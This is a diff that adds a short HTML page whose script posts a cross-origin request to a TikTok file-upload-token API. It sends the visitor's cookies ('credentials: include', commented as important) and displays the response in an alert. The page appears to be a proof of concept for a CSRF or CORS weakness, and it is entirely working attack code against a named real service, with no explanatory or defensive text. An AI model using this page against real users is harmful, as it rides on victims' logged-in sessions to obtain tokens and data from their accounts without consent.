@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html>
+  <body>
+    <script>
+      fetch("https://www.tiktok.com/csp/at/api/GetFileUploadToken", {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json"
+        },
+        body: JSON.stringify({
+          UploadTerminal: 1,
+          ExpSeconds: 1000,
+          RequestFrom: 1,
+          App: "tt_csp_file_va"
+        }),
+        credentials: "include"  // Send cookies (important!)
+      })
+      .then(res => res.text())
+      .then(data => {
+        console.log("Response:", data);
+        alert("Response: " + data);
+      })
+      .catch(err => {
+        console.error("Request failed:", err);
+      });
+    </script>
+  </body>
+</html>
